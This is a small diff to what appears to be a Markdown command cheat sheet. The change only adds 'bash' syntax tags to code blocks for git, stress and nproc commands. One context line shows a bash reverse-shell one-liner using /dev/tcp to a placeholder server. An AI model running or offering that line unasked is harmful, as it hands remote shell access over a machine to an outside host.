@@ -23,7 +23,7 @@ bash -i >& /dev/tcp/server_ip/3389 0>&1
 ```
 
 ### Target everything but one file
-```
+```bash
 git add !(unit.md)
 ```
 
@@ -59,7 +59,7 @@ stress --cpu 8
 ```
 
 ### Print number of processors
-```
+```bash
 echo $(nproc)
 ```
 
